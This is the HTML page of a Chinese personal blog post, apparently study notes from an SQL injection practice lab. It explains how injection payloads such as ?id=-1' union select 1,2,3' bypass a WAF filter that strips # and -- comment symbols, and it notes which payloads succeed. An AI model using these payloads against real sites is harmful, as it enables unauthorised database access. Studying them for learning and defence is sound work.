@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  
+  <title>SQL注入过滤注释符绕过 | Toast 的博客</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta name="description" content="一.SQL注入过滤注释符绕过当然是除掉数字型的 1.原理因为防火墙，waf的防护，  最后两行是指：当遇到了#，–(&#x2F;是作为分隔符)时，删掉（用replace来代替）使#–的效果失效 2.方法1.?id&#x3D;1’’         可以   ?id&#x3D;1’ group by 4’         不可以#4后面是空字符串，但两者没有任何运算，所以语法错误   ?id&amp;#x3">
+<meta property="og:type" content="article">
+<meta property="og:title" content="SQL注入过滤注释符绕过">
+<meta property="og:url" content="https://toast145145.github.io/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/index.html">
+<meta property="og:site_name" content="Toast 的博客">
+<meta property="og:description" content="一.SQL注入过滤注释符绕过当然是除掉数字型的 1.原理因为防火墙，waf的防护，  最后两行是指：当遇到了#，–(&#x2F;是作为分隔符)时，删掉（用replace来代替）使#–的效果失效 2.方法1.?id&#x3D;1’’         可以   ?id&#x3D;1’ group by 4’         不可以#4后面是空字符串，但两者没有任何运算，所以语法错误   ?id&amp;#x3">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://toast145145.github.io/images/image-20261209171724323.png">
+<meta property="article:published_time" content="2026-12-09T08:59:35.000Z">
+<meta property="article:modified_time" content="2026-12-09T14:29:09.818Z">
+<meta property="article:author" content="Toast145145">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://toast145145.github.io/images/image-20261209171724323.png">
+  
+    <link rel="alternate" href="/atom.xml" title="Toast 的博客" type="application/atom+xml">
+  
+  
+    <link rel="shortcut icon" href="/favicon.png">
+  
+  
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  
+    
+<link rel="stylesheet" href="/fancybox/jquery.fancybox.min.css">
+
+  
+  
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/fork-awesome@1.2.0/css/fork-awesome.min.css">
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+<body>
+  <div id="container">
+    <div id="wrap">
+      <header id="header">
+  <div id="banner"></div>
+  <div id="header-outer" class="outer">
+    <div id="header-title" class="inner">
+      <h1 id="logo-wrap">
+        <a href="/" id="logo">Toast 的博客</a>
+      </h1>
+      
+        <h2 id="subtitle-wrap">
+          <a href="/" id="subtitle">记录学习与折腾</a>
+        </h2>
+      
+    </div>
+    <div id="header-inner" class="inner">
+      <nav id="main-nav">
+        <a id="main-nav-toggle" class="nav-icon"><span class="fa fa-bars"></span></a>
+        
+          <a class="main-nav-link" href="/">Home</a>
+        
+          <a class="main-nav-link" href="/archives">Archives</a>
+        
+      </nav>
+      <nav id="sub-nav">
+        
+        
+          <a class="nav-icon" href="/atom.xml" title="RSS 订阅"><span class="fa fa-rss"></span></a>
+        
+        <a class="nav-icon nav-search-btn" title="搜索"><span class="fa fa-search"></span></a>
+      </nav>
+      <div id="search-form-wrap">
+        <form action="//google.com/search" method="get" accept-charset="UTF-8" class="search-form"><input type="search" name="q" class="search-form-input" placeholder="搜索"><button type="submit" class="search-form-submit">&#xF002;</button><input type="hidden" name="sitesearch" value="https://Toast145145.github.io"></form>
+      </div>
+    </div>
+  </div>
+</header>
+
+      <div class="outer">
+        <section id="main"><article id="post-SQL注入过滤注释符绕过" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" class="article-date">
+  <time class="dt-published" datetime="2026-12-09T08:59:35.000Z" itemprop="datePublished">2026-12-09</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="p-name article-title" itemprop="headline name">
+      SQL注入过滤注释符绕过
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-SQL注入过滤注释符绕过"><a href="#一-SQL注入过滤注释符绕过" class="headerlink" title="一.SQL注入过滤注释符绕过"></a>一.SQL注入过滤注释符绕过</h1><p>当然是除掉数字型的</p>
+<h1 id="1-原理"><a href="#1-原理" class="headerlink" title="1.原理"></a>1.原理</h1><p>因为防火墙，waf的防护，</p>
+<p><img src="https://toast145145.github.io/images/image-20261209171724323.png" alt="image-20261209171724323"></p>
+<p>最后两行是指：当遇到了#，–(&#x2F;是作为分隔符)时，删掉（用replace来代替）使#–的效果失效</p>
+<h1 id="2-方法"><a href="#2-方法" class="headerlink" title="2.方法"></a>2.方法</h1><h3 id="1"><a href="#1" class="headerlink" title="1."></a>1.</h3><p>?id&#x3D;1’’         可以</p>
+<p>  ?id&#x3D;1’ group by 4’         不可以#4后面是空字符串，但两者没有任何运算，所以语法错误</p>
+<p>  ?id&#x3D;-1’union select 1,2,3’         可以</p>
+<h3 id="2"><a href="#2" class="headerlink" title="2."></a>2.</h3><p>?id&#x3D;1’ and ‘1’&#x3D;’1                 可以</p>
+<p> ?id&#x3D;1’ ,1 and ‘1’&#x3D;’1                不可以#where后面只能是布尔值，不可以有逗号</p>
+<p> ?id&#x3D;1’ group by 4 and ‘1’&#x3D;’1      #不可以#被and给覆盖了，且还有后面的limit0,1</p>
+<p> ?id&#x3D;1’ group by 4,1 and ‘1’&#x3D;’1  可以</p>
+<p> ?id&#x3D;-1’ union select 1,2,3,1 and ‘1’&#x3D;’1      不可以#,1系统看成了有四列，就报错</p>
+<p> ?id&#x3D;-1’ union select 1,2,3 and ‘1’&#x3D;’1             可以</p>
+<p>最好使用and语句，不会像or一样在where中将条件给覆盖了</p>
+<p>但是在union select中是要求列数相同的，如果还是，1 and’1’&#x3D;’1的话会使列数加一而报错</p>
+<img src=![image-20261209214059089](https://Toast145145.github.io/images/image-20261209214059089.png) alt="image-20261209214059089" style="zoom:50%;" />
+
+
+
+<p><img src=![image-20261209214126363](https://Toast145145.github.io/images/image-20261209214126363.png) alt="image-20261209214126363" style="zoom:50%;" />这样看来第三行是布尔值，#所以用and时加真条件，用or时加假条件</p>
+<p>就可以在2这个地方进行注入</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" data-id="cmxg855oq0003u0th8uiacciy" data-title="SQL注入过滤注释符绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+    
+<nav id="article-nav">
+  
+  
+    <a href="/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">后一篇</strong>
+      <div class="article-nav-title">SQL的HTTPcookie注入</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+
+</section>
+        
+          <aside id="sidebar">
+  
+    
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签</h3>
+    <div class="widget">
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签云</h3>
+    <div class="widget tagcloud">
+      <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 10px;">SQL注入</a>
+    </div>
+  </div>
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">归档</h3>
+    <div class="widget">
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/12/">十二月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/11/">十一月 2026</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">最新文章</h3>
+    <div class="widget">
+      <ul>
+        
+          <li>
+            <a href="/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/">SQL注入过滤注释符绕过</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/">SQL的HTTPcookie注入</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/">SQL的HTTP头referer</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/08/SQL%E7%9A%84HTTP%E5%A4%B4uagent%E6%B3%A8%E5%85%A5/">SQL的HTTP头uagent注入</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/08/SQL%E7%9A%84POST-%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/">SQL的POST 报错注入</a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+
+  
+</aside>
+        
+      </div>
+      <footer id="footer">
+  
+  <div class="outer">
+    <div id="footer-info" class="inner">
+      
+      &copy; 2026 Toast145145<br>
+      Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
+    </div>
+  </div>
+</footer>
+
+    </div>
+    <nav id="mobile-nav">
+  
+    <a href="/" class="mobile-nav-link">Home</a>
+  
+    <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+</nav>
+    
+
+
+<script src="/js/jquery-3.6.4.min.js"></script>
+
+
+
+  
+<script src="/fancybox/jquery.fancybox.min.js"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+
+
+
+  </div>
+</body>
+</html>
